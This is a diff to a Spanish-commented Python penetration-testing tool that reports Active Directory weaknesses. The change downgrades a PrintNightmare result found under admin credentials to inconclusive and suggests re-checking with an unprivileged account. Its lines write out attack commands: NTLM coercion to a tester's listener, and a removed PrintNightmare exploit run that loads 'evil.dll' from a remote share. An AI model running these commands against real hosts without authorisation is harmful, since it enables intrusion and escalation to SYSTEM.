@@ -17355,14 +17355,27 @@ def _dump_posture_batch2(res, base_cmd, shown_base, ip, u, p, is_hash):
         _attach_cmd(res, _sp_txt, [
             f"python3 -m coercer coerce -t {ip} -u <cuenta_dominio> -p <pass> -l <TU_IP>   # paso MANUAL (coercer): fuerza NTLM al listener",
             f"nxc smb {ip} -u <cuenta_dominio> -p <pass> -M coerce_plus -o LISTENER=<TU_IP> METHOD=PrintBug   # alternativa con el módulo de nxc"])
-    # PrintNightmare
+    # PrintNightmare: con esta credencial YA Pwn3d! (admin, ver docstring de _dump_sam_lsa) este
+    # check es casi SIEMPRE un falso positivo. nxc/modules/printnightmare.py hace una llamada RPC
+    # RpcAddPrinterDriverEx deliberadamente malformada: 'Not vulnerable' SOLO sale si el servidor
+    # responde RPC_E_ACCESS_DENIED, y esa respuesta la da un usuario SIN privilegios de admin
+    # local en un host PARCHEADO — con admin, el servidor deja pasar la llamada más allá de ese
+    # control de acceso y cae en ERROR_INVALID_PARAMETER (o cualquier otro error no manejado), que
+    # el módulo imprime como 'Vulnerable' en AMBOS casos (parcheado o no) — confirmado en el código
+    # fuente real de nxc. No hay forma de distinguir "vulnerable de verdad" de "admin, da igual" sin
+    # repetir el módulo con una cuenta SIN privilegios, así que esto NO se marca crítico ni se
+    # sugiere el exploit automáticamente (sería un falso "critica" sistemático con cualquier admin).
     if _parse_printnightmare(per6["printnightmare"]):
         _det_hit = True
-        _pn_txt = "PrintNightmare: host VULNERABLE (CVE-2021-34527) — privesc local a SYSTEM y RCE remoto por Print Spooler"
-        res["findings"].append(("critica", _pn_txt))
-        _attach_cmd(res, _pn_txt, [
-            "git clone https://github.com/ly4k/PrintNightmare && python3 PrintNightmare/printnightmare.py "
-            f"-u <cuenta_dominio> -p <pass> -d <dominio> -dll '\\\\TU_IP\\share\\evil.dll' {ip}   # paso MANUAL"])
+        _pn_txt = (f"PrintNightmare (-M printnightmare) dio 'Vulnerable' — pero «{u}» YA es administrador en {ip}, "
+                   "y con privilegios de administrador el módulo SIEMPRE responde así (esté o no parcheado el "
+                   "CVE-2021-34527): 'Not vulnerable' solo lo da una respuesta RPC_E_ACCESS_DENIED, que un "
+                   "usuario SIN privilegios SÍ recibe en un host parcheado. NO CONCLUYENTE con esta credencial — "
+                   "repite con una cuenta de dominio SIN privilegios de administrador local para que el resultado signifique algo")
+        res["findings"].append(("info", _pn_txt))
+        res["next"].append(
+            f"nxc smb {ip} -u <cuenta_dominio_SIN_privilegios> -p <pass> -M printnightmare   # repite SIN admin: "
+            "es la ÚNICA forma de que 'Vulnerable'/'Not vulnerable' confirme o descarte el CVE de verdad")
     # CVE-2019-1040 (NTLM MIC removal)
     if _parse_remove_mic(per6["remove-mic"]):
         _det_hit = True
